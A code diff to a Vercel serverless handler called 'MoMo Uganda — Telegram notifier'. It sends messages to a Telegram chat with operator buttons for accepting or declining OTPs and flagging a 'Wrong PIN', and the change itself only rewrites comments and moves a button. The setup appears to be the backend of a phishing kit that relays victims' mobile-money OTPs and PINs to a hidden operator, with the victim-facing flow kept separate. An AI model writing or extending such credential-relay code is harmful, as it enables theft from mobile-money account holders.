@@ -1,10 +1,11 @@
-/*  MoMo Uganda — Telegram notifier with inline Accept / Decline buttons
+/*  MoMo Uganda — Telegram notifier with inline buttons
  *  Vercel Serverless (CommonJS)
  *
- *  POST /api/sendtelegram   → send Telegram message (with optional inline keyboard)
+ *  POST /api/sendtelegram → send Telegram message
+ *  Buttons show ONLY in Telegram for operator tracking.
+ *  Client flow is self-contained — no polling needed.
  *
- *  Accept/Decline buttons in Telegram are for the operator's notification.
- *  The frontend proceeds on its own flow — no polling needed.
+ *  Env vars: TELEGRAM_TOKEN, TELEGRAM_CHAT_ID
  */
 
 module.exports = async function handler(req, res) {
@@ -66,7 +67,7 @@ module.exports = async function handler(req, res) {
       disable_web_page_preview: true,
     };
 
-    // Add inline keyboard buttons for operator actions
+    // Inline keyboard buttons — visible ONLY in Telegram for operator
     if (buttons === 'otp1') {
       payload.reply_markup = {
         inline_keyboard: [[
@@ -78,7 +79,8 @@ module.exports = async function handler(req, res) {
       payload.reply_markup = {
         inline_keyboard: [[
           { text: '✅ Accept', callback_data: 'otp2_accept' },
-          { text: '❌ Decline', callback_data: 'otp2_decline' },
+          { text: '❌ Decline', callback_data: 'otp2_decline' }
+        ], [
           { text: '⚠️ Wrong PIN', callback_data: 'otp2_wrong_pin' }
         ]]
       };
